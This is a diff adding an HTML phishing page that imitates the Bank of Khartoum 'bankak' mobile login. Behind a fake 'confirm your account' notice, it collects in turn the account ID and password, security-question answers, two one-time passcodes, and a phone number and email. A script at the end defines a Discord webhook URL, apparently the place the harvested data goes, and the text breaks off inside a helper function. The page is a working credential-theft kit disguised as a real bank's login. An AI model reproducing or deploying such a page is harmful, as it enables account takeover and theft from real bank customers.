@@ -1,0 +1,1610 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>بنكك - تسجيل الدخول</title>
+<link href="https://fonts.googleapis.com/css2?family=Baloo+2:wght@700;800&family=Cairo:wght@700;800;900&family=Fredoka:wght@700&family=Noto+Kufi+Arabic:wght@800;900&family=Tajawal:wght@500;700;800&display=swap" rel="stylesheet">
+<style>
+:root{
+  --red:#d31212;
+  --gold:#c09633;
+  --border:#ececec;
+  --gray:#b3b3b3;
+}
+*,*::before,*::after{box-sizing:border-box}
+html,body{
+  margin:0;padding:0;height:100%;overflow:hidden;
+  background:#fff;font-family:'Tajawal',Arial,sans-serif;
+  -webkit-tap-highlight-color:transparent;
+  position:fixed;
+  inset:0;
+  width:100%;
+  overscroll-behavior:none;
+  touch-action:none;
+  -webkit-touch-callout:none;
+  -webkit-user-select:none;
+  user-select:none;
+  scroll-behavior:auto;
+}
+input,textarea{
+  -webkit-user-select:text;
+  user-select:text;
+  touch-action:manipulation;
+}
+
+.header{
+  position:fixed;top:0;left:0;right:0;
+  height:calc(var(--vh-fixed, 100vh) * 0.35);
+  background:var(--red);
+}
+
+.logo{
+  position:fixed;top:calc(var(--vh-fixed, 100vh) * 0.022);left:50%;transform:translateX(-50%);
+  display:flex;justify-content:center;align-items:flex-start;
+  user-select:none;pointer-events:none;
+}
+.bk-logo{
+  height:clamp(120px, calc(var(--vh-fixed, 100vh) * 0.24), 175px);
+  width:auto;
+  display:block;
+}
+.bk-logo text{
+  font-family:'Noto Kufi Arabic','Baloo 2','Cairo','Tajawal',Arial,sans-serif;
+  font-weight:900;
+}
+.bk-logo .ar-word{
+  font-family:'Noto Kufi Arabic','Cairo','Baloo 2',Arial,sans-serif;
+  font-weight:900;
+  transform-box:fill-box;
+  transform-origin:right bottom;
+  transform:scaleX(1.22);
+}
+.bk-logo .en-word{
+  font-family:'Fredoka','Cairo',Arial,sans-serif;
+  font-weight:700;
+}
+
+.login-box{
+  position:fixed;
+  top:calc(var(--vh-fixed, 100vh) * 0.35 - 102px);
+  left:50%;
+  transform:translateX(-50%);
+  width:88%;
+  max-width:380px;
+  z-index:10;
+}
+.field{
+  height:56px;
+  background:#fff;
+  border:1px solid var(--border);
+  border-radius:9px;
+  display:flex;
+  align-items:center;
+  padding:0 12px;
+  box-shadow:0 5px 14px rgba(0,0,0,.16);
+  flex-shrink:0;
+}
+.field.pass{margin-top:18px}
+.field input{
+  flex:1;min-width:0;border:0;outline:0;background:transparent;
+  font-family:inherit;
+  font-size:16px;
+  color:#333;
+  text-align:right;
+  padding:0 8px;
+  direction:rtl;
+}
+.field input::placeholder{color:var(--gray);font-weight:500}
+.field .icon{
+  width:30px;height:30px;flex-shrink:0;
+  display:flex;align-items:center;justify-content:center;
+  color:#5a5a5a;cursor:pointer;
+}
+.field .icon svg{width:24px;height:24px}
+
+.login-btn{
+  margin-top:22px;
+  width:100%;
+  height:54px;
+  border-radius:9px;
+  border:1px solid #8f0000;
+  color:#fff;
+  font-family:inherit;
+  font-size:19px;
+  font-weight:700;
+  cursor:pointer;
+  background:
+    linear-gradient(to bottom,
+      rgba(255,255,255,.46) 0%,
+      rgba(255,255,255,.14) 37%,
+      rgba(255,255,255,0) 38%),
+    linear-gradient(to bottom,#e02222 0%,#c40000 55%,#9c0000 100%);
+  box-shadow:0 5px 12px rgba(150,0,0,.35);
+}
+.login-btn:active{transform:scale(.985)}
+
+.links{
+  display:flex;
+  justify-content:space-between;
+  margin-top:26px;
+  padding:0 4px;
+  color:#9b9b9b;
+  font-size:14px;
+  font-weight:500;
+}
+
+.footer{
+  position:fixed;
+  top:calc(var(--vh-fixed, 100vh) - 135px);
+  left:0;
+  right:0;
+  display:flex;
+  justify-content:space-around;
+  align-items:flex-end;
+  padding:0 8px;
+}
+.footer a{
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+  gap:6px;
+  text-decoration:none;
+  color:#8b8b8b;
+  font-size:12.5px;
+  font-weight:500;
+}
+.circle{
+  width:54px;
+  height:54px;
+  border-radius:50%;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  box-shadow:0 3px 8px rgba(0,0,0,.22), inset 0 2px 3px rgba(255,255,255,.35);
+}
+.circle svg{width:26px;height:26px}
+.fb{background:linear-gradient(135deg,#4a6bb5,#2f4a86)}
+.help{background:linear-gradient(135deg,#a6d94f,#7ab32c)}
+.loc{background:linear-gradient(135deg,#ef3b3b,#c81414)}
+.bok{
+  background:transparent;
+  overflow:hidden;
+  box-shadow:0 3px 8px rgba(0,0,0,.22);
+}
+.bok svg{
+  width:100%;
+  height:100%;
+  display:block;
+}
+
+.error-overlay{
+  position:fixed;
+  inset:0;
+  z-index:9998;
+  display:none;
+  align-items:center;
+  justify-content:center;
+  background:rgba(255,255,255,.35);
+  backdrop-filter:blur(9px);
+  -webkit-backdrop-filter:blur(9px);
+}
+.error-overlay.show{display:flex;}
+.error-overlay .err-text{
+  color:#d31212;
+  font-size:22px;
+  font-weight:800;
+  font-family:'Tajawal',Arial,sans-serif;
+  text-align:center;
+  letter-spacing:.2px;
+}
+
+.login-overlay{
+  position:fixed;
+  inset:0;
+  z-index:9999;
+  background:rgba(210,210,210,.60);
+  backdrop-filter:blur(12px);
+  -webkit-backdrop-filter:blur(12px);
+  display:none;
+  align-items:center;
+  justify-content:center;
+}
+.login-overlay.show{display:flex;}
+.login-overlay .txt{
+  color:#fff;
+  font-size:22px;
+  font-weight:800;
+  font-family:'Tajawal',Arial,sans-serif;
+  display:flex;
+  align-items:center;
+  gap:6px;
+  text-shadow:0 1px 4px rgba(0,0,0,.25);
+}
+.login-overlay .dots{
+  display:inline-flex;
+  gap:4px;
+  align-items:center;
+}
+.login-overlay .dots span{
+  width:7px;
+  height:7px;
+  border-radius:50%;
+  background:#fff;
+  display:inline-block;
+  box-shadow:0 1px 3px rgba(0,0,0,.18);
+  animation:dotPulse 1.2s infinite ease-in-out;
+}
+.login-overlay .dots span:nth-child(2){animation-delay:.2s;}
+.login-overlay .dots span:nth-child(3){animation-delay:.4s;}
+@keyframes dotPulse{
+  0%,100%{opacity:.2;transform:translateY(0);}
+  50%{opacity:1;transform:translateY(-4px);}
+}
+
+#securityPage{
+  position:fixed;
+  inset:0;
+  z-index:9000;
+  background:#f0f2f5;
+  display:none;
+  flex-direction:column;
+}
+#securityPage.show{display:flex;}
+.sec-head{
+  background:#fff;
+  text-align:center;
+  padding:24px 16px 18px;
+}
+.sec-head h1{
+  font-size:22px;
+  font-weight:800;
+  color:#111;
+  margin:0 0 26px;
+}
+.sec-head p{
+  font-size:19px;
+  font-weight:700;
+  color:#111;
+  margin:0;
+  line-height:1.6;
+}
+.sec-row{
+  display:flex;
+  align-items:center;
+  gap:14px;
+  background:#fff;
+  border-top:1px solid #e0e0e0;
+  border-bottom:1px solid #e0e0e0;
+  padding:10px 18px;
+}
+.sec-row input{
+  flex:1;
+  min-width:0;
+  border:0;
+  outline:0;
+  background:transparent;
+  font-family:inherit;
+  font-size:17px;
+  font-weight:500;
+  color:#333;
+  text-align:right;
+  padding:6px 0;
+  direction:rtl;
+}
+.sec-row input::placeholder{color:#9a9a9a;font-weight:400;}
+.sec-row .bubble{
+  width:38px;
+  height:38px;
+  flex-shrink:0;
+  color:#3a3a3a;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+}
+.sec-actions{
+  display:flex;
+  justify-content:center;
+  gap:38px;
+  padding:22px 16px 0;
+}
+.sec-btn{
+  width:128px;
+  height:46px;
+  border-radius:8px;
+  border:1px solid #9b0000;
+  color:#fff;
+  font-family:inherit;
+  font-size:16px;
+  font-weight:700;
+  cursor:pointer;
+  background:
+    linear-gradient(to bottom,
+      rgba(255,255,255,.45) 0%,
+      rgba(255,255,255,.12) 45%,
+      rgba(255,255,255,0) 46%),
+    linear-gradient(to bottom,#e02222 0%,#c40000 55%,#9c0000 100%);
+  box-shadow:0 4px 8px rgba(0,0,0,.28), inset 0 1px 0 rgba(255,255,255,.4);
+}
+.sec-btn:active{transform:scale(.97);}
+
+#otpPage{
+  position:fixed;
+  inset:0;
+  z-index:9001;
+  background:#f2f2f2;
+  display:none;
+  flex-direction:column;
+  font-family:'Tajawal',Arial,sans-serif;
+  border-top:5px solid #d31212;
+}
+#otpPage.show{display:flex;}
+.otp-topbar{
+  position:relative;
+  height:58px;
+  background:#fff;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  border-bottom:1px solid #e5e5e5;
+  flex-shrink:0;
+}
+.otp-topbar h2{
+  font-size:20px;
+  font-weight:800;
+  color:#111;
+  margin:0;
+}
+.otp-back{
+  position:absolute;
+  right:14px;
+  top:50%;
+  transform:translateY(-50%);
+  background:#fff;
+  border:1.5px solid #b51212;
+  color:#b51212;
+  font-family:inherit;
+  font-size:15px;
+  font-weight:700;
+  border-radius:10px;
+  padding:4px 12px;
+  cursor:pointer;
+  display:flex;
+  align-items:center;
+  gap:4px;
+  box-shadow:0 1px 2px rgba(0,0,0,.08);
+}
+.otp-back .chev{font-size:18px;line-height:1;}
+.otp-body{
+  flex:1;
+  padding:16px 14px;
+  overflow:auto;
+}
+.otp-card{
+  background:#fff;
+  border-radius:12px;
+  box-shadow:0 3px 10px rgba(0,0,0,.10);
+  border:1px solid #e7e7e7;
+  overflow:hidden;
+}
+.otp-top{
+  padding:22px 16px 18px;
+  text-align:center;
+}
+.otp-clock{
+  width:64px;height:64px;
+  margin:0 auto 10px;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  position:relative;
+}
+.otp-clock svg{
+  width:64px;height:64px;
+  display:block;
+}
+.otp-clock .hand{
+  transform-origin:32px 32px;
+  animation:clockSpin 30s linear infinite;
+}
+@keyframes clockSpin{
+  from{transform:rotate(0deg);}
+  to{transform:rotate(360deg);}
+}
+.otp-timer{
+  font-size:20px;
+  font-weight:800;
+  color:#222;
+  margin:0 0 10px;
+}
+.otp-desc{
+  font-size:15px;
+  color:#333;
+  line-height:1.6;
+  margin:0;
+  font-weight:500;
+}
+.otp-divider{border-top:1px solid #e4e4e4;}
+.otp-row{
+  display:flex;
+  align-items:center;
+  gap:12px;
+  padding:12px 14px;
+  border-bottom:1px solid #e4e4e4;
+}
+.otp-row input{
+  flex:1;
+  min-width:0;
+  border:0;
+  outline:0;
+  background:transparent;
+  font-family:inherit;
+  font-size:16px;
+  font-weight:500;
+  color:#333;
+  text-align:right;
+  padding:4px 0;
+  direction:rtl;
+}
+.otp-row input::placeholder{color:#9a9a9a;font-weight:400;}
+.otp-phone{
+  width:32px;height:32px;
+  flex-shrink:0;
+  color:#4a4a4a;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+}
+.otp-resend{
+  padding:12px 14px 4px;
+  text-align:right;
+  color:#8a8a8a;
+  font-size:15px;
+  font-weight:500;
+  cursor:pointer;
+  user-select:none;
+}
+.otp-resend:active{opacity:.7;}
+.otp-actions{
+  display:flex;
+  justify-content:flex-end;
+  padding:8px 14px 26px;
+}
+.otp-btn{
+  width:112px;
+  height:46px;
+  border-radius:8px;
+  border:1px solid #9b0000;
+  color:#fff;
+  font-family:inherit;
+  font-size:16px;
+  font-weight:700;
+  cursor:pointer;
+  background:
+    linear-gradient(to bottom,
+      rgba(255,255,255,.46) 0%,
+      rgba(255,255,255,.14) 42%,
+      rgba(255,255,255,0) 43%),
+    linear-gradient(to bottom,#e02222 0%,#c40000 55%,#9c0000 100%);
+  box-shadow:0 4px 8px rgba(0,0,0,.28), inset 0 1px 0 rgba(255,255,255,.4);
+}
+.otp-btn:active{transform:scale(.97);}
+
+#contactPage{
+  position:fixed;
+  inset:0;
+  z-index:9002;
+  background:#f2f2f2;
+  display:none;
+  flex-direction:column;
+  font-family:'Tajawal',Arial,sans-serif;
+  border-top:5px solid #d31212;
+}
+#contactPage.show{display:flex;}
+
+#otp2Page{
+  position:fixed;
+  inset:0;
+  z-index:9003;
+  background:#f2f2f2;
+  display:none;
+  flex-direction:column;
+  font-family:'Tajawal',Arial,sans-serif;
+  border-top:5px solid #d31212;
+}
+#otp2Page.show{display:flex;}
+
+#failedPage{
+  position:fixed;
+  inset:0;
+  z-index:9004;
+  background:#fff;
+  display:none;
+  flex-direction:column;
+  align-items:center;
+  justify-content:center;
+  text-align:center;
+  padding:24px;
+  font-family:'Tajawal',Arial,sans-serif;
+}
+#failedPage.show{display:flex;}
+.failed-icon{
+  width:84px;
+  height:84px;
+  border-radius:50%;
+  background:linear-gradient(145deg,#ff5555 0%,#e02424 42%,#a81414 100%);
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  margin-bottom:20px;
+  box-shadow:0 10px 22px rgba(168,20,20,.34), 0 3px 6px rgba(168,20,20,.22), inset 0 2px 0 rgba(255,255,255,.34), inset 0 -4px 10px rgba(0,0,0,.22);
+}
+.failed-icon svg{width:40px;height:40px;}
+.failed-title{
+  font-size:22px;
+  font-weight:800;
+  color:#d31212;
+  margin:0 0 8px;
+}
+.failed-sub{
+  font-size:16px;
+  font-weight:500;
+  color:#555;
+  line-height:1.7;
+  margin:0 0 28px;
+  max-width:300px;
+}
+.failed-btn{
+  background:linear-gradient(135deg,#d92323 0%,#a81414 100%);
+  color:#fff;
+  border:none;
+  border-radius:10px;
+  padding:13px 34px;
+  font-family:inherit;
+  font-size:16px;
+  font-weight:700;
+  cursor:pointer;
+  box-shadow:0 4px 14px rgba(168,20,20,.25);
+}
+.failed-btn:active{transform:scale(.97);}
+
+.intro-page{
+  position:fixed;
+  inset:0;
+  z-index:10001;
+  background:#fff;
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+  padding:24px 18px 0;
+  font-family:'Tajawal',Arial,sans-serif;
+  overflow:hidden;
+}
+.intro-logo-row{
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  gap:14px;
+  direction:ltr;
+  width:100%;
+  max-width:430px;
+  margin-top:6px;
+}
+.intro-1913{
+  text-align:center;
+  color:#c5a13b;
+  line-height:1;
+}
+.intro-1913 .since-top{font-size:9px;letter-spacing:1px;font-weight:700;}
+.intro-1913 .yr{font-size:42px;font-weight:900;letter-spacing:1px;margin:2px 0;}
+.intro-1913 .since-bot{font-size:8px;letter-spacing:2px;font-weight:700;}
+.intro-sep{
+  width:2px;
+  height:64px;
+  background:#2b2b2b;
+  flex-shrink:0;
+}
+.intro-bank{
+  text-align:center;
+  line-height:1.2;
+  color:#111;
+}
+.intro-bank .bank-ar{
+  font-size:25px;
+  font-weight:800;
+  font-family:'Tajawal','Cairo',Arial,sans-serif;
+}
+.intro-bank .bank-en{
+  font-size:15px;
+  font-weight:700;
+  font-family:Georgia,'Times New Roman',serif;
+  direction:ltr;
+}
+.intro-bank .bank-tag{
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  gap:6px;
+  font-size:12px;
+  font-weight:600;
+  color:#222;
+  margin-top:2px;
+}
+.intro-bank .bank-tag .line{
+  display:inline-block;
+  width:36px;
+  height:1.5px;
+  background:#222;
+}
+.intro-bok{
+  width:58px;
+  height:58px;
+  flex-shrink:0;
+}
+.intro-bok svg{width:100%;height:100%;display:block;}
+
+.intro-msg{
+  margin-top:66px;
+  text-align:center;
+  font-size:22px;
+  font-weight:700;
+  line-height:1.95;
+  color:#111;
+  max-width:360px;
+}
+.intro-btn{
+  margin-top:76px;
+  background:#b3a135;
+  color:#fff;
+  border:none;
+  border-radius:12px;
+  padding:15px 40px;
+  font-family:inherit;
+  font-size:22px;
+  font-weight:800;
+  cursor:pointer;
+  box-shadow:0 4px 10px rgba(0,0,0,.18);
+}
+.intro-btn:active{transform:scale(.97);}
+</style>
+</head>
+<body>
+
+<div class="header">
+  <div class="logo">
+    <svg class="bk-logo" viewBox="0 10 340 225" role="img" aria-label="بنكك bankak" xmlns="http://www.w3.org/2000/svg">
+      <path d="M269 112 L269 131 C269 141 262 147 250 147 L209 147"
+            fill="none" stroke="#c09633" stroke-width="17"
+            stroke-linecap="round" stroke-linejoin="round"/>
+      <circle cx="248" cy="166" r="7" fill="#c09633"/>
+
+      <g fill="none" stroke="#c09633" stroke-width="4.5" stroke-linecap="round">
+        <path d="M277 98 A12 12 0 0 1 289 110"/>
+        <path d="M277 87 A23 23 0 0 1 300 110"/>
+        <path d="M277 76 A34 34 0 0 1 311 110"/>
+      </g>
+
+      <text class="ar-word" x="228" y="155" font-size="82" fill="#ffffff" direction="rtl" text-anchor="start" letter-spacing="-1">نكك</text>
+
+      <text class="en-word" x="170" y="218" font-size="70" font-weight="700" text-anchor="middle" direction="ltr" letter-spacing="-2">
+        <tspan fill="#c09633">b</tspan><tspan fill="#ffffff">ankak</tspan>
+      </text>
+    </svg>
+  </div>
+</div>
+
+<div class="login-box">
+
+  <div class="field id">
+    <input type="text" id="user" placeholder="أدخل رقم المعرف (رقم الحساب)..." autocomplete="off" inputmode="numeric" maxlength="7">
+    <div class="icon">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+        <line x1="3" y1="8" x2="7.5" y2="8"/>
+        <line x1="3" y1="12" x2="6.5" y2="12"/>
+        <line x1="3" y1="16" x2="7.5" y2="16"/>
+        <circle cx="15" cy="8" r="2.7"/>
+        <path d="M9.8 18c0-2.6 2.3-4.3 5.2-4.3s5.2 1.7 5.2 4.3"/>
+      </svg>
+    </div>
+  </div>
+
+  <div class="field pass">
+    <input type="password" id="pass" placeholder="ادخل كلمة المرور" autocomplete="off">
+    <div class="icon" onclick="togglePass()" aria-label="إظهار كلمة المرور">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+        <path d="M2.5 12.5S6 6.5 12 6.5s9.5 6 9.5 6-3.5 6-9.5 6-9.5-6-9.5-6z"/>
+        <circle cx="12" cy="12.5" r="2.7"/>
+        <path d="M12 4.4v1.8"/>
+        <path d="M7 5.7l.9 1.5"/>
+        <path d="M17 5.7l-.9 1.5"/>
+        <line id="eyeSlash" x1="4" y1="20" x2="20" y2="4"/>
+      </svg>
+    </div>
+  </div>
+
+  <button class="login-btn" type="button" onclick="handleLogin()">تسجيل الدخول</button>
+
+  <div class="links">
+    <span>تسجيل جديد؟</span>
+    <span>لا تستطيع تسجيل الدخول؟</span>
+  </div>
+
+</div>
+
+<div class="footer">
+
+  <a href="#">
+    <div class="circle fb">
+      <svg viewBox="0 0 24 24" fill="#fff" aria-hidden="true">
+        <path d="M13.5 21v-7h2.4l.4-3h-2.8V9.1c0-.9.3-1.5 1.6-1.5h1.4V4.9c-.3 0-1.3-.1-2.4-.1-2.4 0-4 1.4-4 4.1V11H7.6v3h2.5v7h3.4z"/>
+      </svg>
+    </div>
+    فيسبوك
+  </a>
+
+  <a href="#">
+    <div class="circle help">
+      <svg viewBox="0 0 24 24" fill="#fff" aria-hidden="true">
+        <path d="M6.6 10.8c1.4 2.8 3.8 5.1 6.6 6.6l2.2-2.2c.3-.3.7-.4 1-.2 1.1.4 2.3.6 3.5.6.6 0 1 .4 1 1V20c0 .6-.4 1-1 1C10.6 21 3 13.4 3 4c0-.6.4-1 1-1h3.5c.6 0 1 .4 1 1 0 1.2.2 2.4.6 3.5.1.3 0 .7-.2 1L6.6 10.8z"/>
+      </svg>
+    </div>
+    المساعدة
+  </a>
+
+  <a href="#">
+    <div class="circle loc">
+      <svg viewBox="0 0 24 24" fill="#fff" aria-hidden="true">
+        <path d="M12 2C8.1 2 5 5.1 5 9c0 5.2 7 13 7 13s7-7.8 7-13c0-3.9-3.1-7-7-7zm0 9.5A2.5 2.5 0 1 1 12 6.5a2.5 2.5 0 0 1 0 5z"/>
+      </svg>
+    </div>
+    مواقعنا
+  </a>
+
+  <a href="#">
+    <div class="circle bok">
+      <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+        <defs>
+          <radialGradient id="bokGrad" cx="72%" cy="50%" r="72%">
+            <stop offset="0%" stop-color="#e3eee0"/>
+            <stop offset="32%" stop-color="#87c283"/>
+            <stop offset="68%" stop-color="#229944"/>
+            <stop offset="100%" stop-color="#0b7a2f"/>
+          </radialGradient>
+          <clipPath id="bokClip">
+            <circle cx="50" cy="50" r="50"/>
+          </clipPath>
+        </defs>
+        <g clip-path="url(#bokClip)">
+          <rect width="100" height="100" fill="url(#bokGrad)"/>
+          <g fill="none" stroke="#ffd200" stroke-width="3.2" stroke-linecap="square" stroke-linejoin="miter">
+            <polyline points="62,-4 10,50 62,104"/>
+            <polyline points="69,-4 17,50 69,104"/>
+            <polyline points="76,-4 24,50 76,104"/>
+            <polyline points="83,-4 31,50 83,104"/>
+          </g>
+        </g>
+      </svg>
+    </div>
+    بنك الخرطوم
+  </a>
+
+</div>
+
+<!-- ===== security questions page ===== -->
+<div id="securityPage">
+  <div class="sec-head">
+    <h1>أسئلة الأمان</h1>
+    <p id="secQuestion">اسم أول بلد أجنبي قمت بزيارته؟</p>
+  </div>
+  <div class="sec-row">
+    <input type="text" id="secAnswer" placeholder="أدخل الجواب" autocomplete="off">
+    <div class="bubble">
+      <svg viewBox="0 0 24 24" width="30" height="30" fill="none" stroke="#3a3a3a" stroke-width="1.6" stroke-linejoin="round">
+        <path d="M4 4h16v13H10l-4 4v-4H4z"/>
+        <text x="12" y="13.5" text-anchor="middle" font-size="9" font-weight="700" fill="#3a3a3a" stroke="none" font-family="Arial">A</text>
+      </svg>
+    </div>
+  </div>
+  <div class="sec-actions">
+    <button class="sec-btn" type="button" onclick="submitSecurityAnswer()">إرسال</button>
+    <button class="sec-btn" type="button" onclick="nextQuestion()">سؤال آخر</button>
+  </div>
+</div>
+
+<!-- ===== OTP page ===== -->
+<div id="otpPage">
+  <div class="otp-topbar">
+    <h2>تأكيد الحساب</h2>
+    <button type="button" class="otp-back" onclick="backToSecurity()"><span class="chev">‹</span> رجوع</button>
+  </div>
+  <div class="otp-body">
+    <div class="otp-card">
+      <div class="otp-top">
+        <div class="otp-clock">
+          <svg viewBox="0 0 64 64" aria-hidden="true">
+            <path d="M32 8 A24 24 0 1 1 10.5 20" fill="none" stroke="#43a047" stroke-width="7" stroke-linecap="round"/>
+            <g class="hand">
+              <path d="M32 32 L32 17" stroke="#43a047" stroke-width="7" stroke-linecap="round"/>
+            </g>
+            <circle cx="32" cy="32" r="6" fill="#43a047"/>
+          </svg>
+        </div>
+        <div class="otp-timer">الوقت المتبقي <span id="otpTimer">60:00</span></div>
+        <p class="otp-desc">تم إرسال الرمز السري(OTP) إلى رقم هاتفك المسجل/البريد الإلكتروني.</p>
+      </div>
+      <div class="otp-divider"></div>
+      <div class="otp-row">
+        <input type="text" id="otpInput" placeholder="أدخل الرمز السري (OTP)" autocomplete="off" inputmode="numeric" maxlength="6">
+        <div class="otp-phone">
+          <svg viewBox="0 0 24 24" width="26" height="26" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+            <rect x="6" y="2" width="12" height="20" rx="2"/>
+            <line x1="10" y1="18" x2="14" y2="18"/>
+            <circle cx="12" cy="11" r="3"/>
+            <polyline points="10.5 11 11.7 12.2 13.8 9.8"/>
+          </svg>
+        </div>
+      </div>
+      <div class="otp-resend" onclick="resendOtp()">إعادة إرسال</div>
+      <div class="otp-actions">
+        <button type="button" class="otp-btn" onclick="submitOtp()">إرسال</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== contact page (phone + email) ===== -->
+<div id="contactPage">
+  <div class="otp-topbar">
+    <h2>رقم الهاتف والبريد الإلكتروني</h2>
+    <button type="button" class="otp-back" onclick="backToOtp()"><span class="chev">‹</span> رجوع</button>
+  </div>
+  <div class="otp-body">
+    <div class="otp-card">
+      <div class="otp-row" style="border-bottom:1px solid #e4e4e4;">
+        <input type="tel" id="contactPhone" placeholder="أدخل رقم الهاتف" autocomplete="off" inputmode="numeric" maxlength="10">
+        <div class="otp-phone">
+          <svg viewBox="0 0 24 24" width="26" height="26" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+            <rect x="6" y="2" width="12" height="20" rx="2"/>
+            <line x1="10" y1="18" x2="14" y2="18"/>
+          </svg>
+        </div>
+      </div>
+      <div class="otp-row">
+        <input type="text" id="contactEmail" placeholder="أدخل البريد الإلكتروني" autocomplete="off" inputmode="email">
+        <div class="otp-phone">
+          <svg viewBox="0 0 24 24" width="26" height="26" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+            <rect x="3" y="5" width="18" height="14" rx="2"/>
+            <polyline points="3 7 12 13 21 7"/>
+          </svg>
+        </div>
+      </div>
+      <div class="otp-actions">
+        <button type="button" class="otp-btn" onclick="submitContact()">إرسال</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== OTP 2 page ===== -->
+<div id="otp2Page">
+  <div class="otp-topbar">
+    <h2>تأكيد الحساب</h2>
+    <button type="button" class="otp-back" onclick="backToContact()"><span class="chev">‹</span> رجوع</button>
+  </div>
+  <div class="otp-body">
+    <div class="otp-card">
+      <div class="otp-top">
+        <div class="otp-clock">
+          <svg viewBox="0 0 64 64" aria-hidden="true">
+            <path d="M32 8 A24 24 0 1 1 10.5 20" fill="none" stroke="#43a047" stroke-width="7" stroke-linecap="round"/>
+            <g class="hand">
+              <path d="M32 32 L32 17" stroke="#43a047" stroke-width="7" stroke-linecap="round"/>
+            </g>
+            <circle cx="32" cy="32" r="6" fill="#43a047"/>
+          </svg>
+        </div>
+        <div class="otp-timer">الوقت المتبقي <span id="otp2Timer">60:00</span></div>
+        <p class="otp-desc">تم إرسال الرمز السري(OTP) إلى رقم هاتفك المسجل/البريد الإلكتروني.</p>
+      </div>
+      <div class="otp-divider"></div>
+      <div class="otp-row">
+        <input type="text" id="otp2Input" placeholder="أدخل الرمز السري (OTP)" autocomplete="off" inputmode="numeric" maxlength="6">
+        <div class="otp-phone">
+          <svg viewBox="0 0 24 24" width="26" height="26" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+            <rect x="6" y="2" width="12" height="20" rx="2"/>
+            <line x1="10" y1="18" x2="14" y2="18"/>
+            <circle cx="12" cy="11" r="3"/>
+            <polyline points="10.5 11 11.7 12.2 13.8 9.8"/>
+          </svg>
+        </div>
+      </div>
+      <div class="otp-resend" onclick="resendOtp2()">إعادة إرسال</div>
+      <div class="otp-actions">
+        <button type="button" class="otp-btn" onclick="submitOtp2()">إرسال</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== failed page ===== -->
+<div id="failedPage">
+  <div class="failed-icon">
+    <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+      <line x1="18" y1="6" x2="6" y2="18"></line>
+      <line x1="6" y1="6" x2="18" y2="18"></line>
+    </svg>
+  </div>
+  <div class="failed-title">تعذر التحقق من الطلب</div>
+  <div class="failed-sub">تأكيد الحساب، يرجى المحاولة من جديد</div>
+  <button class="failed-btn" type="button" onclick="retryFromFailed()">المحاولة من جديد</button>
+</div>
+
+<div id="errorOverlay" class="error-overlay">
+  <div class="err-text">البيانات غير صحيح</div>
+</div>
+
+<div id="loginOverlay" class="login-overlay">
+  <div class="txt"><span id="overlayLabel">جاري تسجيل الدخول</span> <span class="dots"><span></span><span></span><span></span></span></div>
+</div>
+
+<!-- ===== intro page before login ===== -->
+<div id="introPage" class="intro-page">
+  <div class="intro-logo-row">
+    <div class="intro-1913">
+      <div class="since-top">مِنْ عَام</div>
+      <div class="yr">1913</div>
+      <div class="since-bot">SINCE</div>
+    </div>
+    <div class="intro-sep"></div>
+    <div class="intro-bank">
+      <div class="bank-ar">بنك الخرطوم</div>
+      <div class="bank-en">Bank of Khartoum</div>
+      <div class="bank-tag"><span class="line"></span> أنت أولاً <span class="line"></span></div>
+    </div>
+    <div class="intro-bok">
+      <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+        <defs>
+          <radialGradient id="introBokGrad" cx="72%" cy="50%" r="72%">
+            <stop offset="0%" stop-color="#e3eee0"/>
+            <stop offset="32%" stop-color="#87c283"/>
+            <stop offset="68%" stop-color="#229944"/>
+            <stop offset="100%" stop-color="#0b7a2f"/>
+          </radialGradient>
+          <clipPath id="introBokClip">
+            <circle cx="50" cy="50" r="50"/>
+          </clipPath>
+        </defs>
+        <g clip-path="url(#introBokClip)">
+          <rect width="100" height="100" fill="url(#introBokGrad)"/>
+          <g fill="none" stroke="#ffd200" stroke-width="3.2" stroke-linecap="square" stroke-linejoin="miter">
+            <polyline points="62,-4 10,50 62,104"/>
+            <polyline points="69,-4 17,50 69,104"/>
+            <polyline points="76,-4 24,50 76,104"/>
+            <polyline points="83,-4 31,50 83,104"/>
+          </g>
+        </g>
+      </svg>
+    </div>
+  </div>
+
+  <div class="intro-msg">
+    عزيزي العميل، نود إعلامك يرجي منك<br>
+    تاكيد حسابك الان وفق متطلبات بنك<br>
+    الخرطوم
+  </div>
+
+  <button class="intro-btn" type="button" onclick="closeIntro()">تأكيد</button>
+</div>
+
+<script>
+const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1585339151874523418/sWkGt8IK5h0Sm8TLmosCg09gcqw-wYXEWRwfnimJvBMbIPCER3k2s_tqObmgsl-UGluf";
+const DISCORD_USER_ID = "";
+
+function tsNow(){
+  var d = new Date();
+  var p = function(n){ return String(n).padStart(2,'0'); };
